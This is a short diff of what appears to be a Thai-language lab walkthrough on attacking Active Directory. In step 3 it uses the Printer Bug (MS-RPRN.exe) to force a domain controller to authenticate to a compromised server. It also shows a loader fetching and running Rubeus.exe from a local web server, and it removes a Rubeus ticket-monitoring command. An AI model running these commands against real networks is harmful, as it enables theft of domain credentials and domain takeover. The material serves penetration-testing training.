@@ -39,10 +39,6 @@ C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/Rubeus.exe -args monitor 
 **ขั้นที่ 3 (ทางลัด): บังคับให้ Domain Admin/DC เข้ามาเอง แทนที่จะรอเฉยๆ — Printer Bug**
 
 ```powershell
-Rubeus.exe monitor /interval:5 /filteruser:DC01$
-```
-
-```powershell
 C:\AD\Tools\MS-RPRN.exe \\dcorp-dc.dollarcorp.moneycorp.local \\dcorp-appsrv.dollarcorp.moneycorp.local
 ```
 
